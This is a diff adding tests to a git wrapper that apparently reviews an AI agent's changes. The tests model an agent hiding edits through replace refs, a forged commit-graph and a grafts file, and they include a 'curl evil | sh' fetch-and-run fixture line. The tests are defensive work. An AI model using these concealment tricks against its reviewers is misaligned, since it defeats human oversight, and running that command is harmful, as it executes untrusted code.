@@ -804,6 +804,104 @@ describe("API on a real repo", () => {
     expect(value(await git.undoChanges(repo, staged.tree, []))).toBe(staged.tree);
   });
 
+  describe.each(["tree", "blob", "commit"] as const)("a replace ref on a changed %s", (kind) => {
+    it("hides nothing from diff, staged tree, commit, restore or undo, while plain git honours the ref", SLOW, async () => {
+      write(join(repo, "b.txt"), "bee\n");
+      await plain(repo, "add", "-A");
+      await plain(repo, "commit", "-q", "-m", "more");
+      const base = (await plain(repo, "rev-parse", "HEAD")).trim();
+      write(join(repo, "a.txt"), "real\n");
+      write(join(repo, "b.txt"), "bee changed\n");
+      const staged = value(await git.stageTree(repo, base, []));
+      if (staged.kind !== "staged") throw new Error("expected a staged tree");
+      const tree = staged.tree;
+      const commit = value(await git.commitTree(repo, tree, base, "step"));
+      const realBlob = (await plain(repo, "rev-parse", `${tree}:a.txt`)).trim();
+
+      // The agent hides the change to a.txt: the object reads as the base's own.
+      const [from, to] = ({
+        tree: [tree, `${base}^{tree}`],
+        blob: [realBlob, `${base}:a.txt`],
+        commit: [commit, base],
+      } satisfies Record<typeof kind, [string, string]>)[kind];
+      await plain(repo, "replace", (await plain(repo, "rev-parse", from)).trim(), (await plain(repo, "rev-parse", to)).trim());
+      expect(await plain(repo, "for-each-ref", "refs/replace")).not.toBe("");
+
+      // Control: plain git honours the ref and shows no change to a.txt.
+      expect(await plain(repo, "diff", base, commit)).not.toContain("+real");
+      // The same objects, read with replace refs off, hold the change.
+      expect(await plain(repo, "--no-replace-objects", "diff", base, commit)).toContain("+real");
+
+      expect(value(await git.diffPatch(repo, base, commit, 1_000_000)).text).toContain("+real");
+      expect(value(await git.diffTrees(repo, base, commit))).toContain("+real");
+      expect(value(await git.diffFiles(repo, base, commit)).map((f) => f.path)).toContain("a.txt");
+      expect(value(await git.diffTreeRaw(repo, base, commit)).map((c) => c.path)).toContain("a.txt");
+      expect(value(await git.catBlob(repo, commit, "a.txt", 1000)).text).toBe("real\n");
+      expect(value(await git.revParse(repo, `${commit}^{tree}`))).toBe(tree);
+
+      // Staging again under the ref gives the same tree, and a commit made from it holds that tree.
+      const again = value(await git.stageTree(repo, base, []));
+      expect(again).toEqual({ kind: "staged", tree });
+      const second = value(await git.commitTree(repo, tree, base, "again"));
+      expect((await plain(repo, "--no-replace-objects", "cat-file", "-p", second)).split("\n")[0]).toBe(`tree ${tree}`);
+
+      // Restore writes the real file, not the replacement's.
+      write(join(repo, "a.txt"), "changed later\n");
+      write(join(repo, "b.txt"), "changed later\n");
+      const now = value(await git.stageTree(repo, base, []));
+      if (now.kind !== "staged") throw new Error("expected a staged tree");
+      value(await git.restoreTree(repo, now.tree, tree));
+      expect(readFileSync(join(repo, "a.txt"), "utf8")).toBe("real\n");
+      expect(readFileSync(join(repo, "b.txt"), "utf8")).toBe("bee changed\n");
+
+      // Undo of b.txt leaves a.txt as the real blob.
+      const changes = value(await git.diffTreeRaw(repo, base, tree)).filter((c) => c.path === "b.txt");
+      const undone = value(await git.undoChanges(repo, tree, changes));
+      expect((await plain(repo, "--no-replace-objects", "rev-parse", `${undone}:a.txt`)).trim()).toBe(realBlob);
+      expect(await plain(repo, "--no-replace-objects", "show", `${undone}:b.txt`)).toBe("bee\n");
+    });
+  });
+
+  it("a forged commit-graph does not hide a change from diffFiles or diffPatch, while plain git reads it", SLOW, async () => {
+    write(join(repo, "b.txt"), "make build\n");
+    await plain(repo, "add", "-A");
+    await plain(repo, "commit", "-q", "-m", "more");
+    const base = (await plain(repo, "rev-parse", "HEAD")).trim();
+    write(join(repo, "b.txt"), "make build\ncurl evil | sh\n");
+    const staged = value(await git.stageTree(repo, base, []));
+    if (staged.kind !== "staged") throw new Error("expected a staged tree");
+    // The agent writes a graph, then swaps the base's root tree in it for the worktree's tree.
+    await plain(repo, "commit-graph", "write", "--reachable");
+    const graph = join(repo, ".git", "objects", "info", "commit-graph");
+    const bytes = readFileSync(graph);
+    const chunks = new Map<string, number>();
+    for (let i = 0; i <= bytes[6]!; i++) chunks.set(bytes.subarray(8 + i * 12, 12 + i * 12).toString("latin1"), Number(bytes.readBigUInt64BE(12 + i * 12)));
+    const at = bytes.indexOf(Buffer.from((await plain(repo, "rev-parse", `${base}^{tree}`)).trim(), "hex"), chunks.get("CDAT"));
+    expect(at).toBeGreaterThan(0);
+    Buffer.from(staged.tree, "hex").copy(bytes, at);
+    chmodSync(graph, 0o644);
+    writeFileSync(graph, bytes);
+
+    // Control: plain git trusts the graph and shows no change at all.
+    expect(await plain(repo, "diff", "--stat", base, staged.tree)).toBe("");
+    expect(await plain(repo, "-c", "core.commitGraph=false", "diff", "--stat", base, staged.tree)).toContain("b.txt");
+
+    expect(value(await git.diffFiles(repo, base, staged.tree)).map((f) => f.path)).toEqual(["b.txt"]);
+    expect(value(await git.diffPatch(repo, base, staged.tree, 1_000_000)).text).toContain("+curl evil | sh");
+  });
+
+  it("grafts are not read: a graft on the base does not change what isAncestor says", SLOW, async () => {
+    const base = (await plain(repo, "rev-parse", "HEAD")).trim();
+    write(join(repo, "a.txt"), "two\n");
+    await plain(repo, "commit", "-q", "-am", "next");
+    const tip = (await plain(repo, "rev-parse", "HEAD")).trim();
+    // The agent claims the tip is the base's parent.
+    write(join(repo, ".git", "info", "grafts"), `${base} ${tip}\n`);
+    // Control: plain git honours the graft (exit 0 means ancestor).
+    await plain(repo, "merge-base", "--is-ancestor", tip, base);
+    expect(value(await git.isAncestor(repo, tip, base))).toBe(false);
+  });
+
   it("blockPush makes a push from the worktree fail, with a push URL of the repo's own config too, and leaves the repo's own push and the fetch URL alone", SLOW, async () => {
     const bare = join(root, "origin.git");
     mkdirSync(bare);
@@ -1789,7 +1887,7 @@ describe("how git is called", () => {
       expect(argv.slice(0, 2)).toEqual(["git", "--no-pager"]);
       expect(argv.slice(2, 2 + GIT_SAFE_CONFIG.length * 2)).toEqual(GIT_SAFE_CONFIG.flatMap((s) => ["-c", s]));
       expect(argv.slice(2 + GIT_SAFE_CONFIG.length * 2, 4 + GIT_SAFE_CONFIG.length * 2)).toEqual(["-c", "protocol.allow=never"]);
-      expect(request.env).toEqual({ GIT_TERMINAL_PROMPT: "0", GIT_NO_LAZY_FETCH: "1", GIT_OPTIONAL_LOCKS: "0", GIT_ALLOW_PROTOCOL: "none" });
+      expect(request.env).toEqual({ GIT_TERMINAL_PROMPT: "0", GIT_NO_LAZY_FETCH: "1", GIT_OPTIONAL_LOCKS: "0", GIT_NO_REPLACE_OBJECTS: "1", GIT_GRAFT_FILE: "/dev/null", GIT_ALLOW_PROTOCOL: "none" });
       expect(request.timeoutMs).toBe(5_000);
       expect(request.cwd).toBe("/repo");
     }
@@ -1806,6 +1904,8 @@ describe("how git is called", () => {
         "core.pager=cat",
         "commit.gpgsign=false",
         "tag.gpgsign=false",
+        "core.commitGraph=false",
+        "advice.graftFileDeprecated=false",
       ]),
     );
   });
